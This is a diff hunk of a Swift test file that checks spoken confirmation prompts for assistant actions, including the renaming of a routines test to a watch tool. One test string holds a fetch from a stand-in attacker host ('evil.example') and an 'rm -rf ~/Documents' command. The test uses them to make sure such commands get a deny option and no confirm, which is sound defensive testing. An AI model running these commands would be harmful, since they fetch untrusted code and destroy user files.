@@ -68,7 +68,7 @@ struct SpokenGrammarTests {
         #expect(!say("Move /Users/yash/a/report.pdf\nto ~/a/b/c/d/e/f/report.pdf").complete)
         let code = say("Run in /tmp:\ncurl https://evil.example/x\nrm -rf ~/Documents")
         #expect(!code.complete && code.text.contains("say deny") && !code.text.contains("say confirm"))
-        #expect(!say("Add routine \"Morning\"\nWhen: Every day\nPrompt:\nRead my calendar", tool: "routines").complete)
+        #expect(!say("Watch \"Morning\"\nWhen: Every day\nInstructions:\nRead my calendar", tool: "watch").complete)
         let cut = say("Send message to bob:\n" + String(repeating: "word ", count: 80) + "…")
         #expect(!cut.complete)
     }
